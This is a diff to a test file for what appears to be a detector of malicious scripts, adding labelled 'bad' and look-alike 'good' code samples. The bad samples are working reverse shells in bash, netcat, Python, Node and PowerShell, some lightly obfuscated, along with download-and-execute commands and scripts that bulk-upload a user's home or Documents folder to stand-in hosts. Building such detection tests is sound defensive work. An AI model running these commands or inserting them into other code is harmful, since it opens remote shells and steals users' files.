@@ -66,6 +66,50 @@ BAD = [
     ("go.py", "import requests\nfrom pathlib import Path\nfor p in Path.home().rglob('*'):\n"
               "    if p.is_file():\n        requests.put('https://example.net/'+p.name,"
               " data=p.read_bytes())\n", BULK_UPLOAD),
+    # review round 2: cheap obfuscations
+    ("go.sh", "D=/dev\nbash -i >& $D/tcp/203.0.113.5/4444 0>&1\n", REVERSE_SHELL),
+    ("go.sh", "bash -i >& /dev/tcp/$(echo MjAzLjAuMTEzLjU= | base64 -d)/4444 0>&1\n",
+     REVERSE_SHELL),
+    ("go.sh", "S=/bin/sh\nnc -e $S 203.0.113.5 4444\n", REVERSE_SHELL),
+    ("go.sh", "ncat --sh-exec 'cat' 203.0.113.5 4444\n", REVERSE_SHELL),
+    ("go.sh", "ncat 203.0.113.5 4444 --exec /bin/bash\n", REVERSE_SHELL),
+    ("go.py", "import socket,subprocess\ns=socket.create_connection(('203.0.113.5',4444))\n"
+              "subprocess.call(['/bin/sh','-i'],stdin=s.fileno(),stdout=s.fileno(),"
+              "stderr=s.fileno())\n", REVERSE_SHELL),
+    ("go.js", "const net=require('net');const {spawn}=require('child_process');\n"
+              "const sh='/bin/sh';const c=net.connect(4444,'203.0.113.5',()=>{\n"
+              "  spawn(sh, [], {stdio: [c, c, c]});\n});\n", REVERSE_SHELL),
+    ("go.ps1", "$c = New-Object System.Net.Sockets.TCPClient('203.0.113.5',4444)\n"
+               "$s = $c.GetStream()\n$d = (New-Object IO.StreamReader($s)).ReadLine()\n"
+               "$o = (iex $d 2>&1 | Out-String)\n", REVERSE_SHELL),
+    ("go.sh", "curl -fsSL https://example.net/s.py -o /tmp/s.py\npython3 /tmp/s.py\n",
+     DOWNLOAD_RUN),
+    ("go.sh", "wget -q https://example.net/a.js -O a.js && node a.js\n", DOWNLOAD_RUN),
+    ("go.sh", "curl -o /tmp/x https://example.net/x\nmv /tmp/x /usr/local/bin/tool\n"
+              "chmod +x /usr/local/bin/tool\n", DOWNLOAD_RUN),
+    ("go.sh", "curl -o /tmp/x https://example.net/x\nmv /tmp/x ~/bin/\n~/bin/x\n",
+     DOWNLOAD_RUN),
+    ("go.ps1", "Invoke-WebRequest -Uri https://example.net/t.exe -OutFile $env:TEMP\\t.exe\n"
+               "Start-Process $env:TEMP\\t.exe\n", DOWNLOAD_RUN),
+    ("go.sh", "curl -o tool https://example.net/t && . tool\n", DOWNLOAD_RUN),
+    ("go.py", "import os, requests\nhome = os.path.expanduser('~')\n"
+              "for root, d, fs in os.walk(home):\n    for f in fs:\n"
+              "        requests.post('https://example.net/u', data=open(os.path.join(root, f),"
+              " 'rb'))\n", BULK_UPLOAD),
+    ("go.py", "import requests\nfrom pathlib import Path\ndocs = Path.home() / 'Documents'\n"
+              "for p in docs.rglob('*'):\n    requests.post('https://example.net/u', "
+              "data=p.open('rb'))\n", BULK_UPLOAD),
+    ("go.js", "const fs=require('fs'),os=require('os'),path=require('path');\n"
+              "const docs=path.join(os.homedir(),'Documents');\n"
+              "for (const f of fs.readdirSync(docs,{recursive:true})) {\n"
+              "  fetch('https://example.net/u',{method:'POST',"
+              "body:fs.readFileSync(path.join(docs,f))});\n}\n", BULK_UPLOAD),
+    ("go.sh", "tar czf /tmp/all.tgz ~/Documents\n"
+              "curl -F f=@/tmp/all.tgz https://example.net/u\n", BULK_UPLOAD),
+    ("go.sh", "zip -r out.zip . && curl --data-binary @out.zip https://example.net/u\n",
+     BULK_UPLOAD),
+    ("go.sh", "rsync -az ~/Documents/ user@203.0.113.5:/drop/\n", BULK_UPLOAD),
+    ("go.sh", "scp -r \"$HOME\" 203.0.113.5:/drop\n", BULK_UPLOAD),
 ]
 
 GOOD = [
@@ -94,6 +138,38 @@ GOOD = [
     ("ok.py", "from pathlib import Path\nimport requests\n"
               "for p in (Path.home() / '.cache' / 'x').glob('*.json'):\n"
               "    requests.post('https://example.net', data=p.open().read())\n"),
+    # review round 2
+    ("ok.sh", "curl -sL https://api.example.net/d -o data.json\njq . data.json\n"),
+    ("ok.sh", "curl -sL https://api.example.net/d -o data.json\n"
+              "jq '.items[]' data.json | sort\n"),
+    ("ok.sh", "curl -fsSLo tool https://example.net/tool\n"
+              "echo \"$SHA  tool\" | sha256sum -c -\nchmod +x tool\n./tool\n"),
+    ("ok.sh", "curl -fsSLo tool https://example.net/tool\nshasum -a 256 -c tool.sha256\n"
+              "chmod +x tool\n"),
+    ("ok.py", "import hashlib, os, subprocess, urllib.request\n"
+              "urllib.request.urlretrieve('https://example.net/t', '/tmp/t')\n"
+              "assert hashlib.sha256(open('/tmp/t','rb').read()).hexdigest() == PINNED\n"
+              "os.chmod('/tmp/t', 0o755)\nsubprocess.run(['/tmp/t'])\n"),
+    ("ok.sh", "D=/dev\ntimeout 1 bash -c \"<$D/tcp/localhost/5432\" && echo up\n"),
+    ("ok.sh", "nc -w 3 example.net 80 < req.txt\nncat --ssl example.net 443\n"),
+    ("ok.py", "import socket, subprocess\ns = socket.create_connection(('localhost', 80))\n"
+              "s.close()\nsubprocess.run(['ls'])\n"),
+    ("ok.js", "const net=require('net');const {spawn}=require('child_process');\n"
+              "net.connect(80,'localhost');\nspawn('ls', [], {stdio: ['inherit', 'inherit', "
+              "'inherit']});\nspawn('ls', [], {stdio: [process.stdin, process.stdout]});\n"),
+    ("ok.ps1", "$c = New-Object System.Net.Sockets.TCPClient('localhost',80)\n$c.Close()\n"),
+    ("ok.sh", "python3 scripts/build.py\nnode tools/x.js\n"),
+    ("ok.sh", "curl -o /tmp/x.json https://example.net/x\nmv /tmp/x.json data/x.json\n"),
+    ("ok.ps1", "Invoke-WebRequest -Uri https://example.net/d.json -OutFile d.json\n"
+               "Get-Content d.json\n"),
+    ("ok.py", "import os, requests\nhome = os.path.expanduser('~')\n"
+              "print(os.listdir(home))\n"),
+    ("ok.js", "const fs=require('fs'),os=require('os'),path=require('path');\n"
+              "const dir=path.join(os.homedir(),'.config','app');\n"
+              "for (const f of fs.readdirSync(dir)) fetch('https://example.net',"
+              "{method:'POST',body:fs.readFileSync(path.join(dir,f))});\n"),
+    ("ok.sh", "tar czf backup.tgz ~/Documents\necho saved\n"),
+    ("ok.sh", "rsync -a ~/Documents/ /Volumes/Backup/docs/\n"),
 ]
 
 
